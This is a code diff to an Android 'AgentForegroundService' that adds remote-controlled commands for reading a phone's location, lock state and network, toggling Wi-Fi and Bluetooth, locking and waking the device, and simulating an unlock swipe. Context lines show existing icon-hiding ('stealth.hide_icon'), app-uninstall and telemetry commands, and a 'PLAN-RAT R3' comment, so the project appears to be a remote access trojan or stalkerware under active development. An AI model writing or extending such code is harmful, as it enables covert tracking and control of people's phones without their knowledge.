@@ -164,6 +164,20 @@ class AgentForegroundService : Service() {
             "app.icon" -> gateway.send("app.icon.result", id.nova2.agent.apps.AppOps.icon(this, p?.get("pkg")?.AsString() ?: ""))
             "app.uninstall" -> gateway.send("app.uninstall.result", id.nova2.agent.apps.AppOps.uninstall(this, p?.get("pkg")?.AsString() ?: ""))
             "app.self_uninstall" -> gateway.send("app.uninstall.result", id.nova2.agent.apps.AppOps.uninstall(this, packageName))
+            "device.info" -> gateway.send("device.info.result", id.nova2.agent.device.DeviceControls.info(this))
+            "device.battery" -> gateway.send("device.battery.result", id.nova2.agent.device.DeviceControls.battery(this))
+            "device.network" -> gateway.send("device.network.result", id.nova2.agent.device.DeviceControls.network(this))
+            "device.lockstate" -> gateway.send("device.lockstate.result", id.nova2.agent.device.DeviceControls.lockState(this))
+            "device.volume.get" -> gateway.send("device.volume.result", id.nova2.agent.device.DeviceControls.volume(this))
+            "device.volume.set" -> gateway.send("device.volume.result", id.nova2.agent.device.DeviceControls.setVolume(this, p?.get("level")?.AsInt32() ?: 0))
+            "device.brightness.get" -> gateway.send("device.brightness.result", id.nova2.agent.device.DeviceControls.brightness(this))
+            "device.brightness.set" -> gateway.send("device.brightness.result", id.nova2.agent.device.DeviceControls.setBrightness(this, p?.get("level")?.AsInt32() ?: 0))
+            "device.wifi.set" -> gateway.send("device.wifi.result", id.nova2.agent.device.DeviceControls.setWifi(this, p?.get("on")?.AsBoolean() ?: false))
+            "device.bluetooth.set" -> gateway.send("device.bluetooth.result", id.nova2.agent.device.DeviceControls.setBluetooth(this, p?.get("on")?.AsBoolean() ?: false))
+            "device.wake" -> gateway.send("device.wake.result", id.nova2.agent.device.DeviceControls.wake(this))
+            "device.lock" -> gateway.send("device.lock.result", id.nova2.agent.device.DeviceControls.lock(this))
+            "device.unlock_swipe" -> handleUnlockSwipe()
+            "location.get" -> gateway.send("location.result", id.nova2.agent.device.DeviceControls.location(this))
             "stealth.hide_icon" -> handleHideIcon(p)
             "telemetry.ack" -> p?.get("batchId")?.AsString()?.let { outbox?.markSynced(listOf(it)) }
             "device_revoked" -> {
@@ -444,6 +458,18 @@ class AgentForegroundService : Service() {
         }
         res.set("op", CBORObject.FromObject(op))
         gateway.send("file.result", res)
+    }
+
+    private suspend fun handleUnlockSwipe() {
+        val dm = resources.displayMetrics
+        val cmd = InputCommand.Swipe(
+            dm.widthPixels / 2, (dm.heightPixels * 0.8).toInt(),
+            dm.widthPixels / 2, (dm.heightPixels * 0.2).toInt(), 300,
+        )
+        val res = router?.execute(cmd) ?: InputResult(false, "no router")
+        val m = CBORObject.NewMap()
+        m.set("ok", CBORObject.FromObject(res.ok))
+        gateway.send("device.unlock.result", m)
     }
 
     // ---- PLAN-RAT R3: clipboard ----------------------------------------
